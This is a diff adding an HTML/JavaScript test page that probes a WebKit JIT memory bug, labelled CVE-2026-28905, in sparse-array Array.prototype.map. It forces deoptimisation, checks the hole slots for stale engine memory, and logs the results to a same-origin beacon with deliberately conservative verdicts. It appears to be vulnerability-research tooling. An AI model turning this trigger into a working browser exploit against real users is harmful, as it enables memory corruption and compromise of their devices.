@@ -1,0 +1,277 @@
+<!--
+  p833: CVE-2026-28905 sparse-source re-arm (PhantomNewArrayWithButterfly)
+
+  Why this probe exists
+  ---------------------
+  p665/p666 are retired as CVE oracles. On a dense source Array.prototype.map
+  invokes the callback for every index and writes every result slot, so their
+  `j >= out.calls` classifier cannot observe a callback-unwritten slot, and
+  their "stale" values were ordinary `elem * 2` callback results.
+
+  This probe is the re-arm described in
+  findings/WEBKIT_CVE_2026_28905_PROBE_VALIDITY_AUDIT_2026-11-06.md:
+
+    1. source is SPARSE; map skips hole indices, so the result has slots that
+       no callback invocation writes;
+    2. the check is own-property/hole state at those skipped indices, not
+       "value !== undefined";
+    3. a non-hole value at a skipped index is reported as an unexpected engine
+       result, not as proof of the CVE -- the allocation and JIT-configuration
+       preconditions have to hold before it can be called evidence;
+    4. a normal `elem * 2` value is never counted as stale; when a filled hole
+       happens to equal one, it is labelled index-confusion instead.
+
+  Phases
+  ------
+    A  environment: native map check, timing heuristic for JIT tier (reported,
+       never used to flip a verdict)
+    B  dense-source negative control (upstream PoC shape)
+    C  sparse-source hole semantics, no trigger (does the engine preserve holes
+       at all?) -- if this fails, the probe is uninformative, not a finding
+    D  sparse source + type-change trigger at a written index, which is what
+       forces the OSR exit that materializes the phantom butterfly; hole slots
+       are checked after every call
+    E  sparse source + object-returning callback (pointer-shaped values, so a
+       filled hole is visible as something other than a small integer)
+
+  Verdicts are deliberately conservative:
+    SPARSE-CLEAN               holes preserved, nothing observed
+    UNINFORMATIVE-*            precondition failed (holes not preserved, map
+                               replaced, callback never ran)
+    HOLE-FILLED-UNEXPECTED     a skipped index has an own property; inspect the
+                               emitted value before claiming anything
+
+  CRASH_CLASS: LOW. Renderer-only; no native, no kernel, no writes.
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>p833</title></head>
+<body>p833: CVE-2026-28905 sparse-source re-arm
+<pre id="log" style="color:#0f0;background:#000;font:12px monospace;padding:8px;white-space:pre-wrap"></pre>
+<script>
+(function(){
+'use strict';
+var L=document.getElementById('log'), bQ=[];
+function emit(t,m){var s=t+(m!==undefined?' '+m:''); L.textContent+=s+'\n'; bQ.push(s); flush();}
+function flush(){
+  if(!bQ.length) return;
+  var b=bQ.splice(0,bQ.length);
+  for(var i=0;i<b.length;i++){
+    try{var x=new XMLHttpRequest();x.open('GET','/beacon/P833-'+encodeURIComponent(b[i]),false);x.send();}catch(e){}
+  }
+}
+window.onerror=function(m){emit('ERR',String(m).slice(0,120));flush();};
+
+var f64=new Float64Array(1), u8=new Uint8Array(f64.buffer);
+function d2hex(d){f64[0]=d;var h='';for(var i=7;i>=0;i--)h+=('0'+u8[i].toString(16)).slice(-2);return h;}
+function own(o,k){return Object.prototype.hasOwnProperty.call(o,k);}
+function now(){return (window.performance&&performance.now)?performance.now():Date.now();}
+
+var HASP = own; // keep a stable reference against prototype tampering mid-run
+
+emit('START','v1');flush();
+
+// ================================================================
+// PHASE A: environment checks
+// ================================================================
+try{
+  var mapSrc=Function.prototype.toString.call(Array.prototype.map);
+  emit('A-MAP', mapSrc.indexOf('[native code]')>=0 ? 'native' : 'REPLACED:'+mapSrc.slice(0,40));
+
+  // JIT state by OPTIMIZATION CONTRAST, not by watching for a tier-up step.
+  // The same loop is timed twice: once in a function the engine may optimize,
+  // and once in a function containing a direct eval(), which neither JSC nor
+  // V8 will ever optimize, so it runs at interpreter speed. The ratio is the
+  // engine's own speedup and does not depend on clock resolution, because the
+  // workload is grown until the slow sample is >=15 ms. Validated 2026-12-12
+  // on node (3.6-9.5 -> CONFIRMED) and node --jitless (1.29-1.31 -> JIT-OFF).
+  function jtick(){var m=1e9,p=now();for(var i=0;i<4000;i++){var q=now();if(q>p&&q-p<m)m=q-p;if(m<0.01)break;}return m;}
+  var jtk=jtick();
+  var JNORM=new Function('n','var s=0;for(var i=0;i<n;i++)s=(s+i*3)|0;return s;');
+  var JHOST=new Function('n','var s=0;for(var i=0;i<n;i++)s=(s+i*3)|0;eval("");return s;');
+  var jn=200000, jt, jbest=1e9, jk;
+  for(jk=0;jk<8;jk++){jt=now(); JHOST(jn); jt=now()-jt; if(jt<jbest) jbest=jt;}
+  while(jbest<15 && jn<268435456){ jn*=2; jbest=1e9; for(jk=0;jk<6;jk++){jt=now(); JHOST(jn); jt=now()-jt; if(jt<jbest) jbest=jt;} }
+  for(jk=0;jk<300;jk++) JNORM(jn);
+  var jh=1e9, jnm=1e9;
+  for(jk=0;jk<30;jk++){jt=now(); JHOST(jn); jt=now()-jt; if(jt<jh) jh=jt;}
+  for(jk=0;jk<30;jk++){jt=now(); JNORM(jn); jt=now()-jt; if(jt<jnm) jnm=jt;}
+  var jratio=jnm>0?(jh/jnm):0;
+  emit('A-CLOCK','tick='+jtk.toFixed(3)+'ms,n='+jn+',hostileMin='+jh.toFixed(2)+'ms,normMin='+jnm.toFixed(2)+'ms');
+  emit('A-JITRATIO',jratio.toFixed(2));
+  emit('A-JIT', jratio>=2.0 ? 'JIT-CONFIRMED (interpreter '+jratio.toFixed(1)+'x slower than optimized code)'
+             : (jratio>0 && jratio<=1.6) ? 'JIT-OFF (optimized code no faster than the eval-hostile reference)'
+             : 'JIT-UNKNOWN (ratio '+jratio.toFixed(2)+')');
+  emit('A-JITFEAT','wasm='+(typeof WebAssembly)+',sab='+(typeof SharedArrayBuffer));
+
+  // Does this engine hand back a hole for a sparse source at all? This is the
+  // positive control for every later check.
+  var ctrl=[1,,3,,5];
+  var ctrlSeen=[];
+  var ctrlRes=ctrl.map(function(v,idx){ctrlSeen.push(idx);return v*2;});
+  var ctrlKeys=Object.keys(ctrlRes).join(',');
+  emit('A-HOLECHECK','len='+ctrlRes.length+',keys='+ctrlKeys+',cbIdx='+ctrlSeen.join(','));
+}catch(e){emit('A-ERR',e.name+':'+e.message);}
+flush();
+
+// ================================================================
+// PHASE B: dense-source negative control
+// ================================================================
+try{
+  function denseRun(len, triggerIdx, mode){
+    var calls=0;
+    var arr=[];
+    for(var i=0;i<len;i++) arr.push(i+1);
+    var res=arr.map(function(elem,idx){
+      calls++;
+      if(idx===triggerIdx){
+        if(mode===1) return {t:1};         // type change -> OSR exit
+        if(mode===2) return arguments[2];  // the source array (object)
+      }
+      return elem*2;
+    });
+    return {r:res,calls:calls,len:len};
+  }
+  for(var w=0;w<3000;w++) denseRun(8,-1,0);
+  var dOwn=0,dHole=0,dBad=0;
+  for(var t=0;t<20;t++){
+    var out=denseRun(8, 2+(t%5), 1+(t%2));
+    for(var j=0;j<out.r.length;j++){
+      if(HASP(out.r,j)) dOwn++;
+      else { dHole++; if(j!==2+(t%5)) dBad++; }
+    }
+    if(out.calls!==8) emit('B-CALLS', 'trial='+t+',calls='+out.calls+',len=8');
+  }
+  emit('B-RESULT','own='+dOwn+',holes='+dHole+',unexpectedHoles='+dBad);
+  emit('B-VERDICT', dHole===0 ? 'DENSE-CONTROL-OK' : 'DENSE-CONTROL-ANOMALY');
+}catch(e){emit('B-ERR',e.name+':'+e.message);}
+flush();
+
+// ================================================================
+// PHASE C: sparse-source hole semantics, no trigger.
+// If the engine does not preserve holes here, later phases cannot
+// discriminate anything and the run is uninformative.
+// ================================================================
+try{
+  var src=[1,,3,,5,6,7,8]; // holes at 1 and 3
+  var seen=[];
+  var r=src.map(function(v,idx){seen.push(idx);return v*2;});
+  var keys=Object.keys(r).join(',');
+  var filled=[];
+  for(var j=0;j<r.length;j++){ if(!HASP(r,j)) filled.push(j); }
+  // filled[] holds the INDICES OF HOLES in the result
+  var holesOk=(filled.join(',')==='1,3');
+  var cbSkips=(seen.join(',')==='0,2,4,5,6,7');
+  emit('C-KEYS','keys='+keys+',len='+r.length);
+  emit('C-HOLES','holesAt='+filled.join(',')+',cbIdx='+seen.join(','));
+  emit('C-VERDICT', (holesOk&&cbSkips) ? 'HOLE-SEMANTICS-OK' : 'UNINFORMATIVE-HOLE-SEMANTICS');
+}catch(e){emit('C-ERR',e.name+':'+e.message);}
+flush();
+
+// ================================================================
+// PHASE D: sparse source + type-change trigger at a written index.
+// Warm the exact shape in FTL-eligible form, then deopt at a chosen index.
+// After each call, every result index is checked by own-property, and the
+// source-hole indices must have no own property.
+// ================================================================
+try{
+  var HOLE_A=1, HOLE_B=4, LEN=8;
+  function sparseRun(triggerIdx, mode){
+    var calls=0, cbIdx=[], fired=0;
+    var arr=new Array(LEN);           // length 8, holes at 1 and 4
+    arr[0]=1; arr[2]=3; arr[3]=4; arr[5]=6; arr[6]=7; arr[7]=8;
+    var res=arr.map(function(elem,idx){
+      calls++; cbIdx.push(idx);
+      if(idx===triggerIdx){
+        fired=1;
+        if(mode===1) return {t:1};
+        if(mode===2) return arguments[2];
+      }
+      return elem*2;
+    });
+    return {r:res,calls:calls,cbIdx:cbIdx,fired:fired};
+  }
+
+  for(var w=0;w<6000;w++) sparseRun(-1,0);
+
+  var TRIGS=[2,3,5,6,7];            // written indices only; 1 and 4 are holes
+  var trials=120, fillCount=0, holeObs=0, ownWritten=0, trigFired=0;
+  var emitted=0;
+  for(var t=0;t<trials;t++){
+    var trig=TRIGS[t%TRIGS.length];
+    var mode=1+(t%2);
+    var out=sparseRun(trig,mode);
+    if(out.fired) trigFired++;
+    // Control: the callback must skip the two hole indices.
+    if(out.cbIdx.indexOf(HOLE_A)>=0 || out.cbIdx.indexOf(HOLE_B)>=0){
+      emit('D-CBHOLE','trial='+t+',cbIdx='+out.cbIdx.join(','));
+    }
+    for(var j=0;j<out.r.length;j++){
+      if(HASP(out.r,j)){
+        if(j===HOLE_A||j===HOLE_B){
+          fillCount++;
+          var v=out.r[j], d='';
+          if(typeof v==='number') d='num hex=0x'+d2hex(v)+' v='+v;
+          else if(v===null) d='null';
+          else if(typeof v==='object') d='obj keys='+Object.keys(v).join(',');
+          else if(v===undefined) d='own-undefined';
+          else d='other '+(typeof v);
+          // A small even number matching a neighbouring element's callback
+          // result suggests index confusion, not stale butterfly memory.
+          if(typeof v==='number' && (v===2||v===6||v===8||v===12)) d+=' INDEX-CONFUSION(cb-result)';
+          if(emitted<16){emit('D-FILL','trial='+t+',trig='+trig+',idx='+j+','+d);emitted++;}
+        } else {
+          ownWritten++;
+        }
+      } else {
+        holeObs++;
+        // A hole at a written index is a callback/engine anomaly, not the CVE.
+        if(j!==HOLE_A && j!==HOLE_B && emitted<16){
+          emit('D-WRITTEN-MISSING','trial='+t+',idx='+j+',cbIdx='+out.cbIdx.join(','));emitted++;
+        }
+      }
+    }
+  }
+  emit('D-RESULT','trials='+trials+',triggerFired='+trigFired+',ownWritten='+ownWritten+',holesObserved='+holeObs+',holesFilled='+fillCount);
+  emit('D-VERDICT', fillCount===0 ? 'SPARSE-CLEAN (holes preserved through exit)' : 'HOLE-FILLED-UNEXPECTED n='+fillCount);
+}catch(e){emit('D-ERR',e.name+':'+e.message);}
+flush();
+
+// ================================================================
+// PHASE E: sparse source + object-returning callback.
+// Object results are pointer-shaped, so a filled hole is distinguishable
+// from an integer index mix-up.
+// ================================================================
+try{
+  var H1=2, H2=6, LEN2=10, TRIGS2=[3,4,5,7,8];
+  function objRun(triggerIdx){
+    var arr=new Array(LEN2);
+    arr[0]=1; arr[1]=2; arr[3]=4; arr[4]=5; arr[5]=6; arr[7]=8; arr[8]=9; arr[9]=10;
+    var tag={kind:'r'};
+    return arr.map(function(elem,idx){
+      if(idx===triggerIdx) return tag;   // object at a written index
+      return {v:elem*2};                 // object results everywhere
+    });
+  }
+  for(var w2=0;w2<6000;w2++) objRun(-1);
+  var fill2=0, shown=0;
+  for(var t2=0;t2<80;t2++){
+    var rr=objRun(TRIGS2[t2%TRIGS2.length]);
+    for(var j2=0;j2<rr.length;j2++){
+      if(HASP(rr,j2) && (j2===H1||j2===H2)){
+        fill2++;
+        if(shown<8){
+          var v2=rr[j2];
+          shown++;
+          emit('E-FILL','trial='+t2+',idx='+j2+',type='+(typeof v2)+',keys='+(v2&&typeof v2==='object'?Object.keys(v2).join(','):'-'));
+        }
+      }
+    }
+  }
+  emit('E-RESULT','trials=80,holesFilled='+fill2);
+  emit('E-VERDICT', fill2===0 ? 'SPARSE-OBJ-CLEAN' : 'HOLE-FILLED-UNEXPECTED n='+fill2);
+}catch(e){emit('E-ERR',e.name+':'+e.message);}
+flush();
+
+emit('DONE','p833-complete');flush();
+})();
+</script>
+</body></html>
